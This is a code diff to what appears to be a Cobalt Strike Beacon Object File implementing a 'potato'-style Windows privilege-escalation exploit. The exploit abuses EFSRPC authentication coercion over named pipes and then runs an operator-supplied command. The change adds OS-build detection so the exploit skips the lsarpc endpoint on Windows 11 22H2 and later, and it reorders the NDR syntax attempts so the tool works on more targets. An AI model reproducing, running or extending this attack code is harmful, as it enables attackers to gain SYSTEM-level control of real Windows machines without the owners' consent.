@@ -145,6 +145,24 @@ static void Put64(BYTE* p, unsigned long long v)
     Put32(p + 4, (unsigned int)(v >> 32));
 }
 
+/* 取 OS build：RtlGetVersion 不受 EXE manifest 的兼容性声明影响。
+   Win10 最高 19045；22000=Win11 21H2 / 22621=22H2 / 22631=23H2。
+   MS-EFSR 附录 B<36>: Windows 11 22H2 起 \pipe\lsarpc 不再提供 EFSRPC 端点。 */
+static DWORD OsBuildNumber(void)
+{
+    typedef long (WINAPI *pfnRtlGetVersion)(OSVERSIONINFOW*);
+    HMODULE hNtdll = KERNEL32$LoadLibraryA("ntdll.dll");
+    if (!hNtdll) return 0;
+    pfnRtlGetVersion p = (pfnRtlGetVersion)KERNEL32$GetProcAddress(hNtdll, "RtlGetVersion");
+    if (!p) return 0;
+    OSVERSIONINFOW v;
+    BYTE* pv = (BYTE*)&v;
+    for (unsigned k = 0; k < sizeof(v); k++) pv[k] = 0;
+    v.dwOSVersionInfoSize = sizeof(v);
+    if (p(&v) != 0) return 0;
+    return v.dwBuildNumber;
+}
+
 static BOOL TriggerEfs(void)
 {
     static const BYTE kIidLsa[16] = {   /* c681d488-d850-11d0-8c52-00c04fd90f7e */
@@ -177,11 +195,18 @@ static BOOL TriggerEfs(void)
 
     int sent = 0;
 
+    DWORD build = OsBuildNumber();
+    BeaconPrintf(CALLBACK_OUTPUT, "efs: os build=%lu\n", (unsigned long)build);
+    int skipLsa = (build >= 22621) ? 1 : 0;   /* Win11 22H2+ 没有 lsarpc EFSRPC 端点 */
+    if (skipLsa)
+        BeaconPrintf(CALLBACK_OUTPUT, "efs: build %lu >= 22621 -> skip \\\\.\\pipe\\lsarpc (endpoint removed)\n", (unsigned long)build);
     for (int pi = 0; pi < 2; pi++) {
+        if (pi == 0 && skipLsa) continue;
         const BYTE* iid = (pi == 0) ? kIidLsa : kIidPipe;
 
         /* syntaxMode: 0=只 NDR32，1=只 NDR64，2=NDR32+NDR64（NDR32 在前） */
-        for (int sm = 0; sm < 3; sm++) {
+        for (int smi = 0; smi < 3; smi++) {
+            int sm = (smi == 0) ? 2 : ((smi == 1) ? 1 : 0);
             int pipeUsable = 1;
             for (int attempt = 0; attempt < 6; attempt++) {
                 if (!pipeUsable)
@@ -469,7 +494,7 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "spooler-fix");
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "os-compat");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
